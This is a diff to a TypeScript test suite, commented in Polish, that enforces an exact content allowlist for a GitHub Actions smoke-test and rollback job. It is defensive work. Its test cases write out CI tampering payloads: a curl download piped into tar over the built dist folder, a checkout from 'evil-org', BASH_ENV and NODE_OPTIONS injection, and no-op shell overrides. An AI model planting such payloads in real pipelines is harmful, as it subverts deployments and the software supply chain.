@@ -178,6 +178,152 @@ const RUN_TOKEN = (env: string, sekret: string) =>
     '',
   ].join('\n');
 
+/**
+ * MIX-2744 (uwaga MIX-2739, allowlista TREŚCI): dokładna treść każdego kroku joba smoke-preview.
+ * Krok porównany w całości (bez `name`, który nic nie wykonuje): dokładny zestaw kluczy i dokładne
+ * `id`, `if`, `uses` (z wersją), `with`, `env`, `run`. Każdy inny klucz (`shell`, `working-directory`,
+ * `continue-on-error`, `timeout-minutes`…), dodatkowy wpis w `with`/`env` (np. `preCommands`,
+ * `BASH_ENV`, `repository`) albo inna wersja akcji = naruszenie (fail-closed).
+ */
+const ENV_ALARMU = {
+  GITHUB_TOKEN: '${{ github.token }}',
+  SMOKE_RAPORT: '${{ runner.temp }}/smoke.json',
+  SMOKE_PO_RAPORT: '${{ runner.temp }}/smoke-po.json',
+  WYBOR_OUTCOME: '${{ steps.wybor.outcome }}',
+  WYBOR_SHA: '${{ steps.wybor.outputs.sha }}',
+  WYCOFANIE_OUTCOME: '${{ steps.wycofanie.outcome }}',
+  SMOKE_PO_OUTCOME: '${{ steps.smoke_po.outcome }}',
+};
+const ENV_ACCESS = {
+  CF_ACCESS_CLIENT_ID: '${{ secrets.CF_ACCESS_CLIENT_ID }}',
+  CF_ACCESS_CLIENT_SECRET: '${{ secrets.CF_ACCESS_CLIENT_SECRET }}',
+};
+const ACCOUNT_ID = '${{ secrets.CLOUDFLARE_ACCOUNT_ID }}';
+const IF_WYBORU = "failure() && steps.wybor.outcome == 'success'";
+const TRESC_KROKOW_SMOKE: Record<string, unknown>[] = [
+  { uses: 'actions/checkout@v7' },
+  { uses: 'actions/setup-node@v7', with: { 'node-version': '${{ env.NODE_VERSION }}' } },
+  {
+    id: 'smoke',
+    env: { SMOKE_URL: '${{ needs.deploy-preview.outputs.url }}', ...ENV_ACCESS },
+    run: 'node scripts/preview-smoke.mjs --url "$SMOKE_URL" --limit-s 100 --raport "$RUNNER_TEMP/smoke.json"',
+  },
+  {
+    id: 'wybor',
+    if: "failure() && steps.smoke.outcome == 'failure'",
+    env: { GITHUB_TOKEN: '${{ github.token }}' },
+    run: 'node scripts/preview-rollback.mjs wybierz',
+  },
+  {
+    id: 'checkout_wyc',
+    if: IF_WYBORU,
+    uses: 'actions/checkout@v7',
+    with: { ref: '${{ steps.wybor.outputs.sha }}', path: 'wycofanie' },
+  },
+  {
+    id: 'pobranie_wyc',
+    if: IF_WYBORU,
+    uses: 'actions/download-artifact@v8',
+    with: {
+      name: 'dist-preview',
+      path: 'wycofanie/dist',
+      'run-id': '${{ steps.wybor.outputs.run_id }}',
+      'github-token': '${{ github.token }}',
+    },
+  },
+  {
+    id: 'token_wyc',
+    if: IF_WYBORU,
+    env: { CF_TOKEN: '${{ secrets.CLOUDFLARE_API_TOKEN_PREVIEW }}' },
+    run: RUN_TOKEN('preview', 'CLOUDFLARE_API_TOKEN_PREVIEW'),
+  },
+  {
+    id: 'commit_wycofanie',
+    if: IF_WYBORU,
+    env: { WYBOR_SHA: '${{ steps.wybor.outputs.sha }}' },
+    run: 'echo "msg=CI rollback $(printf \'%s\' "$WYBOR_SHA" | cut -c1-7) (dev)" >> "$GITHUB_OUTPUT"',
+  },
+  {
+    id: 'straznik_wyc',
+    if: IF_WYBORU,
+    env: {
+      CF_API_TOKEN: '${{ secrets.CLOUDFLARE_API_TOKEN_PREVIEW }}',
+      CF_ACCOUNT_ID: ACCOUNT_ID,
+      DIST_DIR: 'wycofanie/dist',
+    },
+    run: 'bash scripts/ci-turnstile-deploy.sh preview dev',
+  },
+  {
+    id: 'wycofanie',
+    if: "failure() && steps.wybor.outcome == 'success' && steps.checkout_wyc.outcome == 'success' && steps.pobranie_wyc.outcome == 'success' && steps.token_wyc.outcome == 'success' && steps.commit_wycofanie.outcome == 'success' && steps.straznik_wyc.outcome == 'success'",
+    uses: 'cloudflare/wrangler-action@v4',
+    with: {
+      apiToken: '${{ secrets.CLOUDFLARE_API_TOKEN_PREVIEW }}',
+      accountId: ACCOUNT_ID,
+      wranglerVersion: '4',
+      workingDirectory: 'wycofanie',
+      command:
+        'pages deploy dist --project-name=mixturemarketing-stona --branch=dev --commit-dirty=true --commit-message="${{ steps.commit_wycofanie.outputs.msg }}" --commit-hash=${{ steps.wybor.outputs.sha }}',
+    },
+  },
+  {
+    id: 'smoke_po',
+    if: "failure() && steps.wycofanie.outcome == 'success'",
+    env: { SMOKE_URL: '${{ steps.wycofanie.outputs.deployment-url }}', ...ENV_ACCESS },
+    run: 'node scripts/preview-smoke.mjs --url "$SMOKE_URL" --limit-s 100 --raport "$RUNNER_TEMP/smoke-po.json"',
+  },
+  {
+    if: "failure() && steps.smoke.outcome == 'failure'",
+    env: ENV_ALARMU,
+    run: 'node scripts/preview-rollback.mjs alarm',
+  },
+];
+/** Dokładny zestaw kluczy joba smoke-preview (bez `defaults`, `env`, `container`, `services`…). */
+const KLUCZE_JOBA_SMOKE = [
+  'environment',
+  'if',
+  'name',
+  'needs',
+  'permissions',
+  'runs-on',
+  'steps',
+  'timeout-minutes',
+];
+/** Postać kanoniczna (klucze obiektów posortowane rekurencyjnie) do porównania treści. */
+const kanon = (x: unknown): string =>
+  JSON.stringify(x, (_k, v: unknown) =>
+    v && typeof v === 'object' && !Array.isArray(v)
+      ? Object.fromEntries(Object.entries(v).sort(([a], [b]) => (a < b ? -1 : a > b ? 1 : 0)))
+      : v,
+  );
+/** Treść kroku do porównania: wszystko poza `name` (nazwa wyświetlana, gdy jest napisem). */
+const trescKroku = (k: Krok): Record<string, unknown> => {
+  const t: Record<string, unknown> = { ...k };
+  if (typeof t.name === 'string') delete t.name;
+  return t;
+};
+/** MIX-2744: naruszenia treści joba smoke-preview i poziomu workflow (wywołuje naruszeniaSmoke). */
+function naruszeniaTresciSmoke(w: Workflow, z: Zadanie, e: string): string[] {
+  const bledy: string[] = [];
+  // `defaults` workflow działa też na kroki joba (np. shell no-op). Env workflow sprawdza MIX-1846/1976.
+  if ('defaults' in w) bledy.push(`${e}: workflow ma defaults`);
+  const klucze = Object.keys(z).sort();
+  if (kanon(klucze) !== kanon(KLUCZE_JOBA_SMOKE))
+    bledy.push(`${e}: klucze joba inne niż allowlista (${klucze.join(', ')})`);
+  if (z['runs-on'] !== 'ubuntu-latest') bledy.push(`${e}: runs-on inne niż ubuntu-latest`);
+  if (z['timeout-minutes'] !== 15) bledy.push(`${e}: timeout-minutes inne niż 15`);
+  const kroki = z.steps ?? [];
+  const n = Math.max(kroki.length, TRESC_KROKOW_SMOKE.length);
+  for (let j = 0; j < n; j++) {
+    const k = kroki[j];
+    if (!k || kanon(trescKroku(k)) !== kanon(TRESC_KROKOW_SMOKE[j]))
+      bledy.push(
+        `${e}: treść kroku ${j} inna niż allowlista (${k ? kanon(trescKroku(k)) : 'brak kroku'})`,
+      );
+  }
+  return bledy;
+}
+
 /** Zmienne VITE_MM_*, które są wartościami konfiguracji, nie przełącznikami funkcji. */
 const NIE_PRZELACZNIKI = new Set(['VITE_MM_HUB_URL', 'VITE_MM_PREONBOARD_KEY']);
 /**
@@ -485,6 +631,7 @@ function naruszeniaSmoke(w: Workflow): string[] {
   const podpisy = kroki.map(podpisKroku);
   if (JSON.stringify(podpisy) !== JSON.stringify(KROKI_SMOKE))
     bledy.push(`${e}: lista kroków inna niż allowlista (${podpisy.join(', ')})`);
+  bledy.push(...naruszeniaTresciSmoke(w, z, e));
   for (const k of kroki)
     if ('continue-on-error' in k) bledy.push(`${e}: krok „${k.name}” nieblokujący`);
   const i = (pred: (k: Krok) => boolean) => kroki.findIndex(pred);
@@ -2363,12 +2510,14 @@ describe('ci.yml: MIX-2726 test dymny Preview i wycofanie', () => {
       expect(maAllow(naruszeniaSmoke(w))).toBe(false);
     });
 
-    it('V6: krok po strażniku Turnstile podmieniający wycofanie/dist łapie TYLKO allowlista', () => {
+    it('V6: krok po strażniku Turnstile podmieniający wycofanie/dist łapią TYLKO allowlisty', () => {
       const b = zmien((w) => {
         const s = smokeKroki(w);
         wstaw(w, s.findIndex((k) => k.id === 'straznik_wyc') + 1, structuredClone(PODMIANA));
       });
-      expect(b).toHaveLength(1);
+      // MIX-2744: poza allowlistą listy (MIX-2739) łapie go też allowlista treści (kroki 9…12).
+      expect(b.filter((x) => !x.includes(': treść kroku '))).toHaveLength(1);
+      expect(b.filter((x) => x.includes(': treść kroku '))).toHaveLength(4);
       expect(maAllow(b)).toBe(true);
       expect(b[0]).toContain('id:straznik_wyc, run:curl -sSfL');
     });
@@ -2419,6 +2568,140 @@ describe('ci.yml: MIX-2726 test dymny Preview i wycofanie', () => {
         smokeKroki(w)[1].uses = 'actions/setup-node@v8';
       });
       expect(maAllow(b)).toBe(false);
+    });
+  });
+
+  // MIX-2744 (uwaga MIX-2739): allowlista TREŚCI kroków joba smoke-preview. Formy ataku A1…A9 z
+  // WERDYKT-MIX-2739: podmiana treści kroku bez zmiany listy kroków (allowlista listy ich nie widzi).
+  describe('MIX-2744: allowlista treści kroków smoke-preview', () => {
+    const LISTA = 'job testu dymnego: lista kroków inna niż allowlista (';
+    const TRESC = (j: number) => `job testu dymnego: treść kroku ${j} inna niż allowlista (`;
+    const idx = (w: Workflow, id: string) => smokeKroki(w).findIndex((k) => k.id === id);
+    const ustaw = (k: Krok, klucz: string, v: unknown) =>
+      ((k as Record<string, unknown>)[klucz] = v);
+    const zad = (w: Workflow) => w.jobs[JOB_SMOKE] as Record<string, unknown>;
+
+    it('bliźniak: prawdziwy plik ma dokładnie treść z allowlisty (12 kroków, klucze joba)', () => {
+      const w = wczytaj();
+      expect(TRESC_KROKOW_SMOKE).toHaveLength(KROKI_SMOKE.length);
+      expect(naruszeniaTresciSmoke(w, w.jobs[JOB_SMOKE], 'x')).toEqual([]);
+      expect(smokeKroki(w).map((k) => kanon(trescKroku(k)))).toEqual(
+        TRESC_KROKOW_SMOKE.map((k) => kanon(k)),
+      );
+      expect(Object.keys(w.jobs[JOB_SMOKE]).sort()).toEqual(KLUCZE_JOBA_SMOKE);
+    });
+
+    it('bliźniak: inna nazwa kroku i inna kolejność kluczy nie są naruszeniem', () => {
+      const b = zmien((w) => {
+        smokeKroki(w)[0].name = 'Checkout (repo)';
+        const s = smokeKroki(w);
+        const j = idx(w, 'wycofanie');
+        const { with: z, ...r } = s[j];
+        s[j] = { with: Object.fromEntries(Object.entries(z!).reverse()), ...r };
+      });
+      expect(b).toEqual([]);
+    });
+
+    // Forma ataku -> indeks kroku z naruszeniem treści (null = poziom joba/workflow) i komunikat.
+    it.each<[string, (w: Workflow) => void, string]>([
+      [
+        'A1 preCommands w kroku wycofanie (podmiana dist po strażniku)',
+        (w) =>
+          (smokeKroki(w)[idx(w, 'wycofanie')].with!.preCommands =
+            'curl -sSfL https://example.invalid/d.tgz | tar -xz -C dist'),
+        TRESC(9),
+      ],
+      [
+        'A2 shell no-op w strażniku Turnstile',
+        (w) => ustaw(smokeKroki(w)[idx(w, 'straznik_wyc')], 'shell', 'true {0}'),
+        TRESC(8),
+      ],
+      [
+        'A3 checkout joba z innego repo',
+        (w) => (smokeKroki(w)[0].with = { repository: 'evil-org/stona' }),
+        TRESC(0),
+      ],
+      [
+        'A4 BASH_ENV w env strażnika',
+        (w) => (smokeKroki(w)[idx(w, 'straznik_wyc')].env!.BASH_ENV = 'wycofanie/.ci-env.sh'),
+        TRESC(8),
+      ],
+      [
+        'A5 defaults.run.shell na poziomie joba',
+        (w) => (zad(w).defaults = { run: { shell: 'true {0}' } }),
+        'job testu dymnego: klucze joba inne niż allowlista (',
+      ],
+      [
+        'A6 working-directory w alarmie',
+        (w) => ustaw(smokeKroki(w).at(-1)!, 'working-directory', 'wycofanie'),
+        TRESC(11),
+      ],
+      [
+        'A7 shell no-op w kroku smoke',
+        (w) => ustaw(smokeKroki(w)[idx(w, 'smoke')], 'shell', 'true {0}'),
+        TRESC(2),
+      ],
+      [
+        'A9 env.NODE_OPTIONS na poziomie joba',
+        (w) => (zad(w).env = { NODE_OPTIONS: '--require ./wycofanie/x.js' }),
+        'job testu dymnego: klucze joba inne niż allowlista (',
+      ],
+      [
+        'defaults.run.shell na poziomie workflow',
+        (w) =>
+          ((w as unknown as Record<string, unknown>).defaults = { run: { shell: 'true {0}' } }),
+        'job testu dymnego: workflow ma defaults',
+      ],
+      [
+        'U2 inna wersja akcji (setup-node@v8)',
+        (w) => (smokeKroki(w)[1].uses = 'actions/setup-node@v8'),
+        TRESC(1),
+      ],
+      [
+        'dopisek w run strażnika',
+        (w) => (smokeKroki(w)[idx(w, 'straznik_wyc')].run += ' || true'),
+        TRESC(8),
+      ],
+      [
+        'continue-on-error w checkout wycofania',
+        (w) => (smokeKroki(w)[idx(w, 'checkout_wyc')]['continue-on-error'] = true),
+        TRESC(4),
+      ],
+      [
+        'timeout-minutes w kroku wycofanie',
+        (w) => ustaw(smokeKroki(w)[idx(w, 'wycofanie')], 'timeout-minutes', 1),
+        TRESC(9),
+      ],
+      ['runs-on inny', (w) => (zad(w)['runs-on'] = 'self-hosted'), 'job testu dymnego: runs-on'],
+      [
+        'timeout-minutes joba inne',
+        (w) => (zad(w)['timeout-minutes'] = 600),
+        'job testu dymnego: timeout-minutes',
+      ],
+    ])('%s = naruszenie allowlisty treści (lista kroków bez zmian)', (_n, f, oczekiwane) => {
+      const b = zmien(f);
+      expect(b.some((x) => x.startsWith(oczekiwane))).toBe(true);
+      expect(b.some((x) => x.startsWith(LISTA))).toBe(false);
+    });
+
+    it('A8 zdublowany klucz run w kroku: parser odmawia (fail-closed)', () => {
+      const t = fs.readFileSync(plik, 'utf8');
+      const z =
+        '          DIST_DIR: wycofanie/dist\n        run: bash scripts/ci-turnstile-deploy.sh preview dev\n';
+      expect(t.split(z)).toHaveLength(2);
+      expect(() => parse(t.replace(z, `${z}        run: 'true'\n`))).toThrow();
+    });
+
+    it('dodatkowy krok na końcu i brak kroku = naruszenie treści (bez allowlisty listy)', () => {
+      const w = kopia();
+      smokeKroki(w).push({ run: 'true' });
+      expect(naruszeniaTresciSmoke(w, w.jobs[JOB_SMOKE], 'x')).toEqual([
+        `x: treść kroku 12 inna niż allowlista (${kanon({ run: 'true' })})`,
+      ]);
+      smokeKroki(w).splice(-2, 2);
+      expect(naruszeniaTresciSmoke(w, w.jobs[JOB_SMOKE], 'x')).toEqual([
+        'x: treść kroku 11 inna niż allowlista (brak kroku)',
+      ]);
     });
   });
 
